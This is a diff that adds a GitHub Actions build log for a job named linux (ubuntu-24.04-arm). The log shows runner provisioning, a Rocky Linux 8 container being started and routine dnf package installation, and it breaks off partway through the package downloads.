@@ -1,0 +1,1211 @@
+﻿2026-12-08T10:38:27.2246427Z Current runner version: '2.338.2'
+2026-12-08T10:38:27.2260746Z ##[group]Runner Image Provisioner
+2026-12-08T10:38:27.2261332Z Hosted Compute Agent
+2026-12-08T10:38:27.2261814Z Version: 20261111.635
+2026-12-08T10:38:27.2262283Z Commit: b8a594ea514ff44cadb5342986c68b1eac6e22ed
+2026-12-08T10:38:27.2262808Z Build Date: 2026-11-11T01:49:01Z
+2026-12-08T10:38:27.2263300Z Worker ID: {23e0f839-a3fa-4707-be55-21ca6221cf15}
+2026-12-08T10:38:27.2263793Z Region: westus2
+2026-12-08T10:38:27.2264212Z Cloud: Azure
+2026-12-08T10:38:27.2264623Z ##[endgroup]
+2026-12-08T10:38:27.2265416Z ##[group]Operating System
+2026-12-08T10:38:27.2265866Z Ubuntu
+2026-12-08T10:38:27.2266222Z 24.04.5
+2026-12-08T10:38:27.2266660Z LTS
+2026-12-08T10:38:27.2267048Z ##[endgroup]
+2026-12-08T10:38:27.2267423Z ##[group]Runner Image
+2026-12-08T10:38:27.2267864Z Image: ubuntu-24.04-arm
+2026-12-08T10:38:27.2268273Z Version: 20261129.199.1
+2026-12-08T10:38:27.2269415Z Included Software: https://github.com/actions/runner-images/blob/ubuntu24-arm64/20261129.199/images/ubuntu/Ubuntu2404-Arm64-Readme.md
+2026-12-08T10:38:27.2270487Z Image Release: https://github.com/actions/runner-images/releases/tag/ubuntu24-arm64%2F20261129.199
+2026-12-08T10:38:27.2271184Z ##[endgroup]
+2026-12-08T10:38:27.2271922Z ##[group]GITHUB_TOKEN Permissions
+2026-12-08T10:38:27.2273165Z Contents: write
+2026-12-08T10:38:27.2273552Z Metadata: read
+2026-12-08T10:38:27.2273947Z ##[endgroup]
+2026-12-08T10:38:27.2275167Z Secret source: Actions
+2026-12-08T10:38:27.2275793Z Cache mode: write
+2026-12-08T10:38:27.2276342Z Prepare workflow directory
+2026-12-08T10:38:27.3363678Z Prepare all required actions
+2026-12-08T10:38:27.3409653Z Getting action download info
+2026-12-08T10:38:27.6395501Z Download action repository 'actions/checkout@v4' (SHA:11d5960a326750d5838078e36cf38b85af677262)
+2026-12-08T10:38:27.7029528Z Download action repository 'actions/upload-artifact@v4' (SHA:ea165f8d65b6e75b540449e92b4886f43607fa02)
+2026-12-08T10:38:27.8946543Z Complete job name: linux (ubuntu-24.04-arm)
+2026-12-08T10:38:27.9286702Z ##[group]Checking docker version
+2026-12-08T10:38:27.9294480Z ##[command]/usr/bin/docker version --format '{{.Server.APIVersion}}'
+2026-12-08T10:38:27.9748816Z '1.48'
+2026-12-08T10:38:27.9754372Z Docker daemon API version: '1.48'
+2026-12-08T10:38:27.9754997Z ##[command]/usr/bin/docker version --format '{{.Client.APIVersion}}'
+2026-12-08T10:38:27.9866842Z '1.48'
+2026-12-08T10:38:27.9875395Z Docker client API version: '1.48'
+2026-12-08T10:38:27.9878826Z ##[endgroup]
+2026-12-08T10:38:27.9880702Z ##[group]Clean up resources from previous jobs
+2026-12-08T10:38:27.9884263Z ##[command]/usr/bin/docker ps --all --quiet --no-trunc --filter "label=97fe25"
+2026-12-08T10:38:27.9971992Z ##[command]/usr/bin/docker network prune --force --filter "label=97fe25"
+2026-12-08T10:38:28.0050640Z ##[endgroup]
+2026-12-08T10:38:28.0051051Z ##[group]Create local container network
+2026-12-08T10:38:28.0056585Z ##[command]/usr/bin/docker network create --label 97fe25 github_network_7494617be8664777a0514bfa6084ae51
+2026-12-08T10:38:28.0384049Z b98091678d9e72a394600cb7ff6e19f0a3ea1c33d446e7f607e495872963ab32
+2026-12-08T10:38:28.0395758Z ##[endgroup]
+2026-12-08T10:38:28.0413699Z ##[group]Starting job container
+2026-12-08T10:38:28.0426707Z ##[command]/usr/bin/docker pull rockylinux:8
+2026-12-08T10:38:28.9550520Z 8: Pulling from library/rockylinux
+2026-12-08T10:38:29.2128612Z b116cf931235: Pulling fs layer
+2026-12-08T10:38:29.6797274Z b116cf931235: Download complete
+2026-12-08T10:38:31.0379115Z b116cf931235: Pull complete
+2026-12-08T10:38:31.0410329Z Digest: sha256:bb506c7fb739275cb4af329f8ff21c558af43b4398bf1bb3d93ae417dac92732
+2026-12-08T10:38:31.0423097Z Status: Downloaded newer image for rockylinux:8
+2026-12-08T10:38:31.0434830Z docker.io/library/rockylinux:8
+2026-12-08T10:38:31.0491891Z ##[command]/usr/bin/docker create --name 1f46849c2dd74d0cbf6cccdc675c4bc2_rockylinux8_2a0fc9 --label 97fe25 --workdir /__w/AttackGuard/AttackGuard --network github_network_7494617be8664777a0514bfa6084ae51  -e "HOME=/github/home" -e GITHUB_ACTIONS=true -e CI=true -v "/var/run/docker.sock":"/var/run/docker.sock" -v "/home/runner/work":"/__w" -v "/home/runner/extracted/externals":"/__e":ro -v "/home/runner/work/_temp":"/__w/_temp" -v "/home/runner/work/_actions":"/__w/_actions" -v "/opt/hostedtoolcache":"/__t" -v "/home/runner/work/_temp/_github_home":"/github/home" -v "/home/runner/work/_temp/_github_workflow":"/github/workflow" --entrypoint "tail" rockylinux:8 "-f" "/dev/null"
+2026-12-08T10:38:34.6844235Z 3ecb675cc47b9ec96089e33e6731f8bcbb1d9270f7a1438b0510cf6a5dece133
+2026-12-08T10:38:34.6872331Z ##[command]/usr/bin/docker start 3ecb675cc47b9ec96089e33e6731f8bcbb1d9270f7a1438b0510cf6a5dece133
+2026-12-08T10:38:34.7905213Z 3ecb675cc47b9ec96089e33e6731f8bcbb1d9270f7a1438b0510cf6a5dece133
+2026-12-08T10:38:34.7915719Z ##[command]/usr/bin/docker ps --all --filter id=3ecb675cc47b9ec96089e33e6731f8bcbb1d9270f7a1438b0510cf6a5dece133 --filter status=running --no-trunc --format "{{.ID}} {{.Status}}"
+2026-12-08T10:38:34.7990492Z 3ecb675cc47b9ec96089e33e6731f8bcbb1d9270f7a1438b0510cf6a5dece133 Up Less than a second
+2026-12-08T10:38:34.8001842Z ##[command]/usr/bin/docker inspect --format "{{range .Config.Env}}{{println .}}{{end}}" 3ecb675cc47b9ec96089e33e6731f8bcbb1d9270f7a1438b0510cf6a5dece133
+2026-12-08T10:38:34.8078673Z HOME=/github/home
+2026-12-08T10:38:34.8079272Z GITHUB_ACTIONS=true
+2026-12-08T10:38:34.8079513Z CI=true
+2026-12-08T10:38:34.8079812Z PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin
+2026-12-08T10:38:34.8091645Z ##[endgroup]
+2026-12-08T10:38:34.8097819Z ##[group]Waiting for all services to be ready
+2026-12-08T10:38:34.8099038Z ##[endgroup]
+2026-12-08T10:38:34.8236139Z ##[group]Run dnf install -y epel-release && dnf install -y python3.12 python3.12-pip rpm-build dpkg tar gzip git
+2026-12-08T10:38:34.8236865Z [36;1mdnf install -y epel-release && dnf install -y python3.12 python3.12-pip rpm-build dpkg tar gzip git[0m
+2026-12-08T10:38:34.8239301Z shell: sh -e {0}
+2026-12-08T10:38:34.8239628Z ##[endgroup]
+2026-12-08T10:38:35.4700900Z Rocky Linux 8 - AppStream                        66 MB/s |  34 MB     00:00    
+2026-12-08T10:38:44.8297100Z Rocky Linux 8 - BaseOS                           15 MB/s |  82 MB     00:05    
+2026-12-08T10:38:52.8892553Z Rocky Linux 8 - Extras                          1.5 MB/s | 1.5 MB     00:01    
+2026-12-08T10:38:53.1447398Z Last metadata expiration check: 0:00:01 ago on Tue Dec  8 10:38:52 2026.
+2026-12-08T10:38:54.3176938Z Dependencies resolved.
+2026-12-08T10:38:54.3184963Z ================================================================================
+2026-12-08T10:38:54.3185453Z  Package                      Arch        Version              Repository  Size
+2026-12-08T10:38:54.3185909Z ================================================================================
+2026-12-08T10:38:54.3186189Z Installing:
+2026-12-08T10:38:54.3186488Z  epel-release                 noarch      8-22.el8             extras      25 k
+2026-12-08T10:38:54.3186791Z Installing dependencies:
+2026-12-08T10:38:54.3187072Z  dbus-glib                    aarch64     0.110-2.el8          baseos     121 k
+2026-12-08T10:38:54.3187468Z  python3-dateutil             noarch      1:2.6.1-6.el8        baseos     250 k
+2026-12-08T10:38:54.3187847Z  python3-dbus                 aarch64     1.2.4-15.el8         baseos     131 k
+2026-12-08T10:38:54.3188329Z  python3-dnf-plugins-core     noarch      4.0.21-25.el8        baseos     262 k
+2026-12-08T10:38:54.3188745Z  python3-six                  noarch      1.11.0-8.el8         baseos      37 k
+2026-12-08T10:38:54.3189143Z  python3-systemd              aarch64     234-8.el8            baseos      79 k
+2026-12-08T10:38:54.3189463Z Installing weak dependencies:
+2026-12-08T10:38:54.3189733Z  dnf-plugins-core             noarch      4.0.21-25.el8        baseos      76 k
+2026-12-08T10:38:54.3189973Z 
+2026-12-08T10:38:54.3190048Z Transaction Summary
+2026-12-08T10:38:54.3190290Z ================================================================================
+2026-12-08T10:38:54.3190537Z Install  8 Packages
+2026-12-08T10:38:54.3190940Z 
+2026-12-08T10:38:54.3191063Z Total download size: 980 k
+2026-12-08T10:38:54.3191263Z Installed size: 3.0 M
+2026-12-08T10:38:54.3191560Z Downloading Packages:
+2026-12-08T10:38:54.8373037Z (1/8): dnf-plugins-core-4.0.21-25.el8.noarch.rp 215 kB/s |  76 kB     00:00    
+2026-12-08T10:38:54.9008012Z (2/8): dbus-glib-0.110-2.el8.aarch64.rpm        291 kB/s | 121 kB     00:00    
+2026-12-08T10:38:54.9612995Z (3/8): python3-dateutil-2.6.1-6.el8.noarch.rpm  525 kB/s | 250 kB     00:00    
+2026-12-08T10:38:55.0287559Z (4/8): python3-dbus-1.2.4-15.el8.aarch64.rpm    687 kB/s | 131 kB     00:00    
+2026-12-08T10:38:55.0411772Z (5/8): python3-six-1.11.0-8.el8.noarch.rpm      459 kB/s |  37 kB     00:00    
+2026-12-08T10:38:55.0994527Z (6/8): python3-dnf-plugins-core-4.0.21-25.el8.n 1.3 MB/s | 262 kB     00:00    
+2026-12-08T10:38:55.1181462Z (7/8): epel-release-8-22.el8.noarch.rpm         321 kB/s |  25 kB     00:00    
+2026-12-08T10:38:55.1460415Z (8/8): python3-systemd-234-8.el8.aarch64.rpm    672 kB/s |  79 kB     00:00    
+2026-12-08T10:38:55.1462878Z --------------------------------------------------------------------------------
+2026-12-08T10:38:55.1463701Z Total                                           1.2 MB/s | 980 kB     00:00     
+2026-12-08T10:38:55.1552697Z Rocky Linux 8 - BaseOS                          1.6 MB/s | 1.6 kB     00:00    
+2026-12-08T10:38:55.2113064Z Importing GPG key 0x6D745A60:
+2026-12-08T10:38:55.2113443Z  Userid     : "Release Engineering <infrastructure@rockylinux.org>"
+2026-12-08T10:38:55.2114037Z  Fingerprint: 7051 C470 A929 F454 CEBE 37B7 15AF 5DAC 6D74 5A60
+2026-12-08T10:38:55.2114842Z  From       : /etc/pki/rpm-gpg/RPM-GPG-KEY-rockyofficial
+2026-12-08T10:38:55.2629651Z Key imported successfully
+2026-12-08T10:38:55.3164221Z Running transaction check
+2026-12-08T10:38:55.3246094Z Transaction check succeeded.
+2026-12-08T10:38:55.3246462Z Running transaction test
+2026-12-08T10:38:55.3424510Z Transaction test succeeded.
+2026-12-08T10:38:55.3427826Z Running transaction
+2026-12-08T10:38:55.3739795Z   Preparing        :                                                        1/1 
+2026-12-08T10:38:55.3787804Z   Installing       : python3-systemd-234-8.el8.aarch64                      1/8 
+2026-12-08T10:38:55.3936616Z   Installing       : python3-six-1.11.0-8.el8.noarch                        2/8 
+2026-12-08T10:38:55.4039929Z   Installing       : python3-dateutil-1:2.6.1-6.el8.noarch                  3/8 
+2026-12-08T10:38:55.4057239Z   Installing       : dbus-glib-0.110-2.el8.aarch64                          4/8 
+2026-12-08T10:38:55.4234577Z   Running scriptlet: dbus-glib-0.110-2.el8.aarch64                          4/8 
+2026-12-08T10:38:55.4390296Z   Installing       : python3-dbus-1.2.4-15.el8.aarch64                      5/8 
+2026-12-08T10:38:55.4443013Z   Installing       : python3-dnf-plugins-core-4.0.21-25.el8.noarch          6/8 
+2026-12-08T10:38:55.4479173Z   Installing       : dnf-plugins-core-4.0.21-25.el8.noarch                  7/8 
+2026-12-08T10:38:55.4499895Z   Installing       : epel-release-8-22.el8.noarch                           8/8 
+2026-12-08T10:38:55.4547771Z   Running scriptlet: epel-release-8-22.el8.noarch                           8/8 
+2026-12-08T10:38:55.4548478Z Many EPEL packages require the CodeReady Builder (CRB) repository.
+2026-12-08T10:38:55.4548926Z It is recommended that you run /usr/bin/crb enable to enable the CRB repository.
+2026-12-08T10:38:55.4549162Z 
+2026-12-08T10:38:55.4822679Z   Verifying        : dbus-glib-0.110-2.el8.aarch64                          1/8 
+2026-12-08T10:38:55.4823931Z   Verifying        : dnf-plugins-core-4.0.21-25.el8.noarch                  2/8 
+2026-12-08T10:38:55.4824370Z   Verifying        : python3-dateutil-1:2.6.1-6.el8.noarch                  3/8 
+2026-12-08T10:38:55.4824811Z   Verifying        : python3-dbus-1.2.4-15.el8.aarch64                      4/8 
+2026-12-08T10:38:55.4825192Z   Verifying        : python3-dnf-plugins-core-4.0.21-25.el8.noarch          5/8 
+2026-12-08T10:38:55.4825561Z   Verifying        : python3-six-1.11.0-8.el8.noarch                        6/8 
+2026-12-08T10:38:55.4826176Z   Verifying        : python3-systemd-234-8.el8.aarch64                      7/8 
+2026-12-08T10:38:55.4991595Z   Verifying        : epel-release-8-22.el8.noarch                           8/8 
+2026-12-08T10:38:55.4992019Z 
+2026-12-08T10:38:55.4992170Z Installed:
+2026-12-08T10:38:55.4992420Z   dbus-glib-0.110-2.el8.aarch64                                                 
+2026-12-08T10:38:55.4992841Z   dnf-plugins-core-4.0.21-25.el8.noarch                                         
+2026-12-08T10:38:55.4993227Z   epel-release-8-22.el8.noarch                                                  
+2026-12-08T10:38:55.4993613Z   python3-dateutil-1:2.6.1-6.el8.noarch                                         
+2026-12-08T10:38:55.4994023Z   python3-dbus-1.2.4-15.el8.aarch64                                             
+2026-12-08T10:38:55.4994405Z   python3-dnf-plugins-core-4.0.21-25.el8.noarch                                 
+2026-12-08T10:38:55.4994951Z   python3-six-1.11.0-8.el8.noarch                                               
+2026-12-08T10:38:55.4995381Z   python3-systemd-234-8.el8.aarch64                                             
+2026-12-08T10:38:55.4995642Z 
+2026-12-08T10:38:55.4995706Z Complete!
+2026-12-08T10:38:57.5206157Z Extra Packages for Enterprise Linux 8 - aarch64 7.7 MB/s |  14 MB     00:01    
+2026-12-08T10:39:00.3010537Z Last metadata expiration check: 0:00:03 ago on Tue Dec  8 10:38:57 2026.
+2026-12-08T10:39:01.8016735Z Package tar-2:1.30-9.el8.aarch64 is already installed.
+2026-12-08T10:39:01.8019302Z Package gzip-1.9-13.el8_5.aarch64 is already installed.
+2026-12-08T10:39:01.8278172Z Dependencies resolved.
+2026-12-08T10:39:01.8340606Z ===============================================================================================
+2026-12-08T10:39:01.8341027Z  Package                      Arch     Version                                 Repo        Size
+2026-12-08T10:39:01.8341535Z ===============================================================================================
+2026-12-08T10:39:01.8341889Z Installing:
+2026-12-08T10:39:01.8342143Z  dpkg                         aarch64  1.20.9-4.el8                            epel       1.5 M
+2026-12-08T10:39:01.8342503Z  git                          aarch64  2.43.7-2.el8_10                         appstream   92 k
+2026-12-08T10:39:01.8342919Z  python3.12                   aarch64  3.12.16-2.el8_10                        appstream   32 k
+2026-12-08T10:39:01.8343307Z  python3.12-pip               noarch   23.2.1-4.el8                            appstream  3.2 M
+2026-12-08T10:39:01.8343792Z  rpm-build                    aarch64  4.14.3-34.el8_10                        appstream  173 k
+2026-12-08T10:39:01.8344130Z Upgrading:
+2026-12-08T10:39:01.8344359Z  expat                        aarch64  2.5.0-10.el8_10                         baseos     125 k
+2026-12-08T10:39:01.8344744Z  gzip                         aarch64  1.9-15.el8_10                           baseos     164 k
+2026-12-08T10:39:01.8345119Z  python3-rpm                  aarch64  4.14.3-34.el8_10                        baseos     155 k
+2026-12-08T10:39:01.8345903Z  rpm                          aarch64  4.14.3-34.el8_10                        baseos     544 k
+2026-12-08T10:39:01.8346290Z  rpm-build-libs               aarch64  4.14.3-34.el8_10                        baseos     151 k
+2026-12-08T10:39:01.8346666Z  rpm-libs                     aarch64  4.14.3-34.el8_10                        baseos     330 k
+2026-12-08T10:39:01.8347123Z  tar                          aarch64  2:1.30-13.el8_10                        baseos     835 k
+2026-12-08T10:39:01.8347438Z Installing dependencies:
+2026-12-08T10:39:01.8347721Z  bzip2                        aarch64  1.0.6-28.el8_10                         baseos      59 k
+2026-12-08T10:39:01.8348083Z  cpio                         aarch64  2.12-11.el8                             baseos     259 k
+2026-12-08T10:39:01.8348446Z  diffutils                    aarch64  3.6-6.el8                               baseos     351 k
+2026-12-08T10:39:01.8349107Z  dwz                          aarch64  0.12-10.el8                             appstream  102 k
+2026-12-08T10:39:01.8349514Z  efi-srpm-macros              noarch   3-3.el8                                 appstream   21 k
+2026-12-08T10:39:01.8349917Z  elfutils                     aarch64  0.190-2.el8                             baseos     552 k
+2026-12-08T10:39:01.8350316Z  emacs-filesystem             noarch   1:26.1-15.el8_10.5                      baseos      71 k
+2026-12-08T10:39:01.8350697Z  file                         aarch64  5.33-26.el8                             baseos      77 k
+2026-12-08T10:39:01.8351080Z  findutils                    aarch64  1:4.6.0-24.el8_10                       baseos     523 k
+2026-12-08T10:39:01.8351471Z  gc                           aarch64  7.6.4-3.el8                             appstream   98 k
+2026-12-08T10:39:01.8351882Z  gdb-headless                 aarch64  8.2-20.1.el8_10                         appstream  3.1 M
+2026-12-08T10:39:01.8352295Z  ghc-srpm-macros              noarch   1.4.2-7.el8                             appstream  8.3 k
+2026-12-08T10:39:01.8352678Z  git-core                     aarch64  2.43.7-2.el8_10                         appstream   11 M
+2026-12-08T10:39:01.8353074Z  git-core-doc                 noarch   2.43.7-2.el8_10                         appstream  3.1 M
+2026-12-08T10:39:01.8353498Z  glibc-gconv-extra            aarch64  2.28-251.el8_10.2                       baseos     1.8 M
+2026-12-08T10:39:01.8353893Z  go-srpm-macros               noarch   2-17.el8                                appstream   12 k
+2026-12-08T10:39:01.8354406Z  groff-base                   aarch64  1.22.3-18.el8                           baseos     989 k
+2026-12-08T10:39:01.8354782Z  guile                        aarch64  5:2.0.14-7.el8                          appstream  3.5 M
+2026-12-08T10:39:01.8355196Z  libatomic_ops                aarch64  7.6.2-3.el8                             appstream   37 k
+2026-12-08T10:39:01.8355587Z  libbabeltrace                aarch64  1.5.4-4.el8                             baseos     188 k
+2026-12-08T10:39:01.8355967Z  libedit                      aarch64  3.1-23.20170329cvs.el8                  baseos      98 k
+2026-12-08T10:39:01.8356370Z  libpkgconf                   aarch64  1.4.2-1.el8                             baseos      33 k
+2026-12-08T10:39:01.8356749Z  libtool-ltdl                 aarch64  2.4.6-25.el8                            baseos      56 k
+2026-12-08T10:39:01.8357180Z  mpdecimal                    aarch64  2.5.1-3.el8                             appstream   92 k
+2026-12-08T10:39:01.8357557Z  ncurses                      aarch64  6.1-10.20180224.el8                     baseos     382 k
+2026-12-08T10:39:01.8357941Z  ocaml-srpm-macros            noarch   5-4.el8                                 appstream  8.3 k
+2026-12-08T10:39:01.8358379Z  openblas-srpm-macros         noarch   2-2.el8                                 appstream  6.9 k
+2026-12-08T10:39:01.8358774Z  openssh                      aarch64  8.0p1-35.el8_10                         baseos     494 k
+2026-12-08T10:39:01.8359211Z  openssh-clients              aarch64  8.0p1-35.el8_10                         baseos     633 k
+2026-12-08T10:39:01.8359640Z  openssl                      aarch64  1:1.1.1k-12.el8_9                       baseos     691 k
+2026-12-08T10:39:01.8359997Z  patch                        aarch64  2.7.6-12.el8_10                         baseos     133 k
+2026-12-08T10:39:01.8360395Z  perl-Carp                    noarch   1.42-396.el8                            baseos      29 k
+2026-12-08T10:39:01.8360790Z  perl-Data-Dumper             aarch64  2.167-399.el8                           baseos      56 k
+2026-12-08T10:39:01.8361214Z  perl-Digest                  noarch   1.17-395.el8                            appstream   26 k
+2026-12-08T10:39:01.8361620Z  perl-Digest-MD5              aarch64  2.55-396.el8                            appstream   36 k
+2026-12-08T10:39:01.8362003Z  perl-Encode                  aarch64  4:2.97-3.el8                            baseos     1.5 M
+2026-12-08T10:39:01.8362472Z  perl-Errno                   aarch64  1.28-423.el8_10.1                       baseos      76 k
+2026-12-08T10:39:01.8362850Z  perl-Error                   noarch   1:0.17025-2.el8                         appstream   45 k
+2026-12-08T10:39:01.8363265Z  perl-Exporter                noarch   5.72-396.el8                            baseos      33 k
+2026-12-08T10:39:01.8363656Z  perl-File-Path               noarch   2.15-2.el8                              baseos      37 k
+2026-12-08T10:39:01.8364053Z  perl-File-Temp               noarch   0.230.600-1.el8                         baseos      62 k
+2026-12-08T10:39:01.8364465Z  perl-Getopt-Long             noarch   1:2.50-4.el8                            baseos      62 k
+2026-12-08T10:39:01.8364842Z  perl-Git                     noarch   2.43.7-2.el8_10                         appstream   79 k
+2026-12-08T10:39:01.8365267Z  perl-HTTP-Tiny               noarch   0.074-3.el8                             baseos      58 k
+2026-12-08T10:39:01.8365668Z  perl-IO                      aarch64  1.38-423.el8_10.1                       baseos     141 k
+2026-12-08T10:39:01.8366056Z  perl-IO-Socket-IP            noarch   0.39-5.el8                              appstream   46 k
+2026-12-08T10:39:01.8366487Z  perl-IO-Socket-SSL           noarch   2.066-4.module+el8.9.0+1517+e71a7a62    appstream  297 k
+2026-12-08T10:39:01.8366939Z  perl-MIME-Base64             aarch64  3.15-396.el8                            baseos      30 k
+2026-12-08T10:39:01.8367412Z  perl-Mozilla-CA              noarch   20160104-7.module+el8.9.0+1521+0101edce appstream   14 k
+2026-12-08T10:39:01.8367851Z  perl-Net-SSLeay              aarch64  1.88-2.module+el8.9.0+1517+e71a7a62     appstream  372 k
+2026-12-08T10:39:01.8368259Z  perl-PathTools               aarch64  3.74-1.el8                              baseos      89 k
+2026-12-08T10:39:01.8368677Z  perl-Pod-Escapes             noarch   1:1.07-395.el8                          baseos      19 k
+2026-12-08T10:39:01.8369277Z  perl-Pod-Perldoc             noarch   3.28-396.el8                            baseos      85 k
+2026-12-08T10:39:01.8369663Z  perl-Pod-Simple              noarch   1:3.35-395.el8                          baseos     212 k
+2026-12-08T10:39:01.8370103Z  perl-Pod-Usage               noarch   4:1.69-395.el8                          baseos      33 k
+2026-12-08T10:39:01.8370508Z  perl-Scalar-List-Utils       aarch64  3:1.49-2.el8                            baseos      65 k
+2026-12-08T10:39:01.8370953Z  perl-Socket                  aarch64  4:2.027-3.el8                           baseos      58 k
+2026-12-08T10:39:01.8371360Z  perl-Storable                aarch64  1:3.11-3.el8                            baseos      94 k
+2026-12-08T10:39:01.8371748Z  perl-Term-ANSIColor          noarch   4.06-396.el8                            baseos      45 k
+2026-12-08T10:39:01.8372165Z  perl-Term-Cap                noarch   1.17-395.el8                            baseos      22 k
+2026-12-08T10:39:01.8372556Z  perl-TermReadKey             aarch64  2.37-7.el8                              appstream   39 k
+2026-12-08T10:39:01.8372998Z  perl-Text-ParseWords         noarch   3.30-395.el8                            baseos      17 k
+2026-12-08T10:39:01.8373432Z  perl-Text-Tabs+Wrap          noarch   2013.0523-395.el8                       baseos      23 k
+2026-12-08T10:39:01.8373824Z  perl-Time-Local              noarch   1:1.280-1.el8                           baseos      32 k
+2026-12-08T10:39:01.8374218Z  perl-URI                     noarch   1.73-4.el8_10                           baseos     116 k
+2026-12-08T10:39:01.8374614Z  perl-Unicode-Normalize       aarch64  1.25-396.el8                            baseos      77 k
+2026-12-08T10:39:01.8375028Z  perl-constant                noarch   1.33-396.el8                            baseos      24 k
+2026-12-08T10:39:01.8375465Z  perl-interpreter             aarch64  4:5.26.3-423.el8_10.1                   baseos     6.3 M
+2026-12-08T10:39:01.8375850Z  perl-libnet                  noarch   3.11-3.el8                              appstream  120 k
+2026-12-08T10:39:01.8376314Z  perl-libs                    aarch64  4:5.26.3-423.el8_10.1                   baseos     1.5 M
+2026-12-08T10:39:01.8376692Z  perl-macros                  aarch64  4:5.26.3-423.el8_10.1                   baseos      72 k
+2026-12-08T10:39:01.8377082Z  perl-parent                  noarch   1:0.237-1.el8                           baseos      19 k
+2026-12-08T10:39:01.8377493Z  perl-podlators               noarch   4.11-1.el8                              baseos     117 k
+2026-12-08T10:39:01.8377882Z  perl-srpm-macros             noarch   1-25.el8                                appstream  9.7 k
+2026-12-08T10:39:01.8378306Z  perl-threads                 aarch64  1:2.21-2.el8                            baseos      59 k
+2026-12-08T10:39:01.8378705Z  perl-threads-shared          aarch64  1.58-2.el8                              baseos      46 k
+2026-12-08T10:39:01.8379147Z  pkgconf                      aarch64  1.4.2-1.el8                             baseos      36 k
+2026-12-08T10:39:01.8379544Z  pkgconf-m4                   noarch   1.4.2-1.el8                             baseos      16 k
+2026-12-08T10:39:01.8379927Z  pkgconf-pkg-config           aarch64  1.4.2-1.el8                             baseos      14 k
+2026-12-08T10:39:01.8380342Z  python-rpm-macros            noarch   3-45.el8                                appstream   15 k
+2026-12-08T10:39:01.8380742Z  python-srpm-macros           noarch   3-45.el8                                appstream   15 k
+2026-12-08T10:39:01.8381238Z  python3-rpm-macros           noarch   3-45.el8                                appstream   14 k
+2026-12-08T10:39:01.8381654Z  python3.12-libs              aarch64  3.12.16-2.el8_10                        appstream  9.8 M
+2026-12-08T10:39:01.8382055Z  python3.12-pip-wheel         noarch   23.2.1-4.el8                            appstream  1.5 M
+2026-12-08T10:39:01.8382472Z  qt5-srpm-macros              noarch   5.15.3-1.el8_10                         appstream  9.6 k
+2026-12-08T10:39:01.8382877Z  redhat-rpm-config            noarch   131-1.el8                               appstream   90 k
+2026-12-08T10:39:01.8383290Z  rust-srpm-macros             noarch   5-2.el8                                 appstream  8.2 k
+2026-12-08T10:39:01.8383709Z  unzip                        aarch64  6.0-48.el8_10                           baseos     189 k
+2026-12-08T10:39:01.8384059Z  xz                           aarch64  5.2.4-4.el8_6                           baseos     152 k
+2026-12-08T10:39:01.8384416Z  zip                          aarch64  3.0-23.el8                              baseos     264 k
+2026-12-08T10:39:01.8384763Z  zstd                         aarch64  1.4.4-1.el8                             appstream  302 k
+2026-12-08T10:39:01.8385073Z Installing weak dependencies:
+2026-12-08T10:39:01.8385418Z  elfutils-debuginfod-client   aarch64  0.190-2.el8                             baseos      75 k
+2026-12-08T10:39:01.8385845Z  python3.12-setuptools        noarch   68.2.2-5.el8_10                         appstream  1.7 M
+2026-12-08T10:39:01.8386210Z Enabling module streams:
+2026-12-08T10:39:01.8386451Z  perl                                  5.26                                                    
+2026-12-08T10:39:01.8386801Z  perl-IO-Socket-SSL                    2.066                                                   
+2026-12-08T10:39:01.8387182Z  perl-libwww-perl                      6.34                                                    
+2026-12-08T10:39:01.8387411Z 
+2026-12-08T10:39:01.8387477Z Transaction Summary
+2026-12-08T10:39:01.8387703Z ===============================================================================================
+2026-12-08T10:39:01.8387965Z Install  98 Packages
+2026-12-08T10:39:01.8388167Z Upgrade   7 Packages
+2026-12-08T10:39:01.8388292Z 
+2026-12-08T10:39:01.8388399Z Total download size: 62 M
+2026-12-08T10:39:01.8388596Z Downloading Packages:
+2026-12-08T10:39:02.4609229Z (1/105): efi-srpm-macros-3-3.el8.noarch.rpm      52 kB/s |  21 kB     00:00    
+2026-12-08T10:39:02.5815755Z (2/105): gc-7.6.4-3.el8.aarch64.rpm             187 kB/s |  98 kB     00:00    
+2026-12-08T10:39:02.5823341Z (3/105): dwz-0.12-10.el8.aarch64.rpm            195 kB/s | 102 kB     00:00    
+2026-12-08T10:39:02.6504882Z (4/105): ghc-srpm-macros-1.4.2-7.el8.noarch.rpm 120 kB/s | 8.3 kB     00:00    
+2026-12-08T10:39:02.6745704Z (5/105): git-2.43.7-2.el8_10.aarch64.rpm        998 kB/s |  92 kB     00:00    
+2026-12-08T10:39:02.9755899Z (6/105): gdb-headless-8.2-20.1.el8_10.aarch64.r 6.1 MB/s | 3.1 MB     00:00    
+2026-12-08T10:39:03.0266531Z (7/105): git-core-doc-2.43.7-2.el8_10.noarch.rp 8.7 MB/s | 3.1 MB     00:00    
+2026-12-08T10:39:03.0466465Z (8/105): go-srpm-macros-2-17.el8.noarch.rpm     163 kB/s |  12 kB     00:00    
+2026-12-08T10:39:03.1250574Z (9/105): libatomic_ops-7.6.2-3.el8.aarch64.rpm  467 kB/s |  37 kB     00:00    
+2026-12-08T10:39:03.2068727Z (10/105): git-core-2.43.7-2.el8_10.aarch64.rpm   19 MB/s |  11 MB     00:00    
+2026-12-08T10:39:03.2146751Z (11/105): mpdecimal-2.5.1-3.el8.aarch64.rpm     1.0 MB/s |  92 kB     00:00    
+2026-12-08T10:39:03.2265747Z (12/105): guile-2.0.14-7.el8.aarch64.rpm         17 MB/s | 3.5 MB     00:00    
+2026-12-08T10:39:03.2765144Z (13/105): ocaml-srpm-macros-5-4.el8.noarch.rpm  119 kB/s | 8.3 kB     00:00    
+2026-12-08T10:39:03.2845466Z (14/105): openblas-srpm-macros-2-2.el8.noarch.r  98 kB/s | 6.9 kB     00:00    
+2026-12-08T10:39:03.2939149Z (15/105): perl-Digest-1.17-395.el8.noarch.rpm   385 kB/s |  26 kB     00:00    
+2026-12-08T10:39:03.3438613Z (16/105): perl-Digest-MD5-2.55-396.el8.aarch64. 537 kB/s |  36 kB     00:00    
+2026-12-08T10:39:03.3613591Z (17/105): perl-Error-0.17025-2.el8.noarch.rpm   586 kB/s |  45 kB     00:00    
+2026-12-08T10:39:03.3661595Z (18/105): perl-Git-2.43.7-2.el8_10.noarch.rpm   1.1 MB/s |  79 kB     00:00    
+2026-12-08T10:39:03.4114393Z (19/105): perl-IO-Socket-IP-0.39-5.el8.noarch.r 676 kB/s |  46 kB     00:00    
+2026-12-08T10:39:03.4368833Z (20/105): perl-IO-Socket-SSL-2.066-4.module+el8 3.8 MB/s | 297 kB     00:00    
